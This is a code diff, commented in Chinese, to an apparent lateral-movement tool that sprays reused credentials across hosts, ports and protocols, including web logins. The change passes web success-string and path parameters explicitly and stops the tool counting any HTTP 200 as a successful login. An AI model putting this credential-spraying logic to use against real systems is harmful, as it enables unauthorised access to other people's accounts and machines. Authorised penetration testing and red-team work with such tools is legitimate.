@@ -193,6 +193,8 @@ def _call_try_login(
     port: int,
     cred: Credential,
     timeout: int,
+    web_success_string: Optional[str] = None,
+    web_path: str = "/",
 ) -> LoginResult:
     """按协议路由, 调用对应的 try_*_login, 返回 LoginResult.
 
@@ -202,6 +204,8 @@ def _call_try_login(
     :param port: 目标端口.
     :param cred: Credential(username/password/source).
     :param timeout: 单次连接超时秒.
+    :param web_success_string: Web 横移命中特征串; 为空时 Web 分支直接 DENIED.
+    :param web_path: Web 横移登录提交路径.
     :return: LoginResult; 协议层未导入或抛未知异常 -> LoginResult(UNREACHABLE/ERROR).
     """
     func = proto_funcs.get(proto)
@@ -231,7 +235,7 @@ def _call_try_login(
             # try_web_login 把任何 200 响应判 SUCCESS → 大量 false-positive。
             # 修复:web 横移必须 caller 显式传 --web-success-string (登录后特征路径/dashboard 等)
             # 才合理;若没有 success_string,直接 hard-fail DENIED,而不是启发式猜"200 就是命中"。
-            if not getattr(args, 'web_success_string', None):
+            if not web_success_string:
                 return LoginResult(
                     status=LoginStatus.DENIED,
                     password=cred.password,
@@ -239,12 +243,12 @@ def _call_try_login(
                 )
             return func(
                 host, port,
-                scheme="http", method="POST", path=getattr(args, 'web_path', '/'),
+                scheme="http", method="POST", path=web_path or "/",
                 user=cred.username, password=cred.password,
                 user_field="username", pass_field="password",
                 body_format="form",
                 success_status=200,
-                success_string=args.web_success_string,
+                success_string=web_success_string,
                 follow_redirects=True,
                 timeout=timeout, delay=0, verify_ssl=False,
             )
@@ -718,14 +722,27 @@ def main() -> int:
     completed = 0
     stop_flag = False
     start_time = time.time()
+    worker_delay = args.delay
+    worker_timeout = args.timeout
+    worker_web_success_string = args.web_success_string
+    worker_web_path = args.web_path
 
     def _worker(cred_arg: Credential, host_arg: str, port_arg: int,
                 proto_arg: str) -> LoginResult:
+        """执行单个横移登录任务.
+
+        :param cred_arg: 当前投递的凭据.
+        :param host_arg: 当前目标主机.
+        :param port_arg: 当前目标端口.
+        :param proto_arg: 当前协议名.
+        :return: 协议层返回的 LoginResult.
+        """
         # per-worker jitter (跟现有 4 个 brute 一致)
-        if args.delay > 0:
-            time.sleep(args.delay * random.uniform(0.7, 1.3))
+        if worker_delay > 0:
+            time.sleep(worker_delay * random.uniform(0.7, 1.3))
         return _call_try_login(proto_funcs, proto_arg, host_arg, port_arg,
-                               cred_arg, args.timeout)
+                               cred_arg, worker_timeout,
+                               worker_web_success_string, worker_web_path)
 
     label = f"brute-reuse (targets={len(targets)} ports={len(ports)} creds={len(creds)})"
     logger.info(f"开始横移 {label}, 任务:{len(tasks)}, 线程:{args.threads}")
